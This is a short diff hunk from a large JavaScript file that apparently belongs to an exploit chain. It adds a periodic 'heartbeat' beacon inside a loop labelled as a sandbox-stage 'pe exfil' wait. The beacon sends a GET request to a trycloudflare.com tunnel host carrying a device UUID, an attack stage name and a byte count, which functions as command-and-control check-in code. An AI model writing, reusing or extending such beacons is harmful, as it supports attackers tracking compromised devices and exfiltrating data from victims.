@@ -13361,6 +13361,13 @@ async function main() {
           print("sbx0 eval returned, pe exfil grace 120s");
           for (let _w = 0; _w < 240; _w++) {
             if (_w % 20 === 0) print("pe exfil wait " + (_w * 0.5) + "s");
+            if (_w % 120 === 0) {
+              try {
+                const hb='https://proposals-ownership-seal-wage.trycloudflare.com/heartbeat?device='
+                  +encodeURIComponent(__labDeviceUUID||'')+'&stage=sbx0_pe&bytes=120';
+                const hx=new XMLHttpRequest(); hx.open('GET',hb,true); hx.send(null);
+              } catch (eH2) {}
+            }
             sleep(500);
           }
           fcall_close();
